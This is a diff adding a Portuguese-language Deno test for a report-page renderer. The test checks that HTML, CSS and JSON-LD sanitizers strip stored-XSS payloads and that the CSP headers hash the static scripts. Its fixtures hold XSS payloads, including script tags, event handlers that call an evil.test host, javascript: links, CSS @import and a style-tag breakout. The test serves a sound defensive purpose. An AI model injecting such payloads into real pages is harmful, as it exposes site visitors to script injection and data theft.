@@ -3,9 +3,16 @@
 
 import { assertEquals } from "https://deno.land/std@0.192.0/testing/asserts.ts";
 import {
+  CABECALHO_CSP_EM_ANALISE,
+  CABECALHO_CSP_LAUDO_PUBLICO,
   reescreverCaminhosMidiaXhtml,
   renderizarPaginaEmAnaliseLaudo,
   renderizarPaginaPublicaLaudo,
+  sanitizarCssLaudo,
+  sanitizarHtmlLaudo,
+  SCRIPT_EM_ANALISE_LAUDO,
+  SCRIPT_LAUDO_PUBLICO,
+  serializarJsonLdSeguro,
 } from "./renderizador_pagina_laudo.ts";
 
 Deno.test("renderizador_pagina_laudo: reescreve caminhos de mídia e materiais e injeta barra de verificação criptográfica, meta tags OpenGraph e materiais anexos para impressão", () => {
@@ -168,4 +175,112 @@ Deno.test("renderizador_pagina_laudo: reescreve caminhos de mídia e materiais e
   );
   assertEquals(htmlEmAnalise.includes("window.location.reload()"), true);
   assertEquals(htmlEmAnalise.includes("Renato Ferreira"), true);
+});
+
+Deno.test("renderizador_pagina_laudo: neutraliza Stored XSS em XHTML, CSS e JSON-LD e gera CSP estrita com hash SHA-256 exato dos scripts estáticos", async () => {
+  const xhtmlMalicioso = `<html><body>
+    <h1>Laudo Seguro</h1>
+    <script>alert("xss1")</script>
+    <img src="midias/foto_1.webp" onerror="fetch('https://evil.test')" onload="alert(1)" />
+    <a href="javascript:alert(2)">Link malicioso</a>
+    <a href="https://arestaclimb.com">Link seguro</a>
+    <iframe src="https://evil.test/phish"></iframe>
+    <svg onload="alert(3)"><script>alert(4)</script></svg>
+    <object data="https://evil.test/x.swf"></object>
+  </body></html>`;
+
+  const htmlLimpo = sanitizarHtmlLaudo(xhtmlMalicioso);
+  assertEquals(htmlLimpo.includes("<script"), false);
+  assertEquals(htmlLimpo.includes("onerror"), false);
+  assertEquals(htmlLimpo.includes("onload"), false);
+  assertEquals(htmlLimpo.includes("javascript:"), false);
+  assertEquals(htmlLimpo.includes("<iframe"), false);
+  assertEquals(htmlLimpo.includes("<svg"), false);
+  assertEquals(htmlLimpo.includes("<object"), false);
+  assertEquals(htmlLimpo.includes("<h1>Laudo Seguro</h1>"), true);
+  assertEquals(htmlLimpo.includes('href="https://arestaclimb.com"'), true);
+
+  const cssMalicioso = `
+    body { color: #222; background: url("javascript:alert(1)"); }
+    @import url("https://evil.test/steal.css");
+    </style><script>alert("css_breakout")</script><style>
+    .x { width: expression(alert(1)); }
+  `;
+  const cssLimpo = sanitizarCssLaudo(cssMalicioso);
+  assertEquals(cssLimpo.toLowerCase().includes("</style"), false);
+  assertEquals(cssLimpo.toLowerCase().includes("<script"), false);
+  assertEquals(cssLimpo.toLowerCase().includes("@import"), false);
+  assertEquals(cssLimpo.toLowerCase().includes("javascript:"), false);
+  assertEquals(cssLimpo.toLowerCase().includes("expression("), false);
+  assertEquals(cssLimpo.includes("color: #222"), true);
+
+  const jsonLdSeguro = serializarJsonLdSeguro({
+    headline: 'Via </script><script>alert("jsonld")</script>',
+  });
+  assertEquals(jsonLdSeguro.includes("</script>"), false);
+  assertEquals(jsonLdSeguro.includes("\\u003c/script\\u003e"), true);
+
+  const v1 = {
+    id_sessao: "sessao_xss",
+    versao: 1,
+    r2_key: "laudos/sessao_xss/v1.epub",
+    tamanho_bytes: 100,
+    hash_epub_sha256: "h1",
+    fingerprint_chave: "abcdef0123456789abcdef0123456789",
+    nome_mantenedor: "Renato",
+    clube_mantenedor: null,
+    indices_zip_json: "{}",
+    materiais_referenciados_json: "[]",
+    status_moderacao: "ativo",
+    motivo_moderacao: null,
+    criado_em: "2026-11-08T00:00:00Z",
+  };
+  const pagina = renderizarPaginaPublicaLaudo({
+    laudo: {
+      id_sessao: "sessao_xss",
+      user_id: "usr_1",
+      categoria: "MANUTENCAO",
+      id_protocolo: "manutencao_ferragens",
+      titulo: 'Via </script><script>alert(1)</script>',
+      escalada_uid: null,
+      latitude: null,
+      longitude: null,
+      versao_atual: 1,
+      criado_em: "2026-11-08T00:00:00Z",
+      atualizado_em: "2026-11-08T00:00:00Z",
+    },
+    versaoExibida: v1,
+    todasVersoes: [v1],
+    chaveInfo: null,
+    totalLaudosAssinadosPelaChave: 1,
+    xhtmlOriginal: xhtmlMalicioso,
+    cssOriginal: cssMalicioso,
+  });
+
+  // Página renderizada não possui onclick inline nem payloads XSS injetados
+  assertEquals(pagina.includes('onclick="'), false);
+  assertEquals(pagina.includes('alert("xss1")'), false);
+  assertEquals(pagina.includes('alert("css_breakout")'), false);
+  assertEquals(pagina.includes("javascript:alert(2)"), false);
+
+  // Verifica que os hashes SHA-256 das constantes CSP correspondem exatamente aos scripts inline estáticos
+  const calcularHashCsp = async (script: string): Promise<string> => {
+    const buf = await crypto.subtle.digest("SHA-256", new TextEncoder().encode(script));
+    let bin = "";
+    for (const b of new Uint8Array(buf)) bin += String.fromCharCode(b);
+    return `'sha256-${btoa(bin)}'`;
+  };
+  assertEquals(
+    CABECALHO_CSP_LAUDO_PUBLICO.includes(await calcularHashCsp(SCRIPT_LAUDO_PUBLICO)),
+    true,
+  );
+  assertEquals(
+    CABECALHO_CSP_EM_ANALISE.includes(await calcularHashCsp(SCRIPT_EM_ANALISE_LAUDO)),
+    true,
+  );
+  assertEquals(CABECALHO_CSP_LAUDO_PUBLICO.includes("'unsafe-inline'"), true);
+  assertEquals(
+    CABECALHO_CSP_LAUDO_PUBLICO.includes("script-src 'unsafe-inline'"),
+    false,
+  );
 });
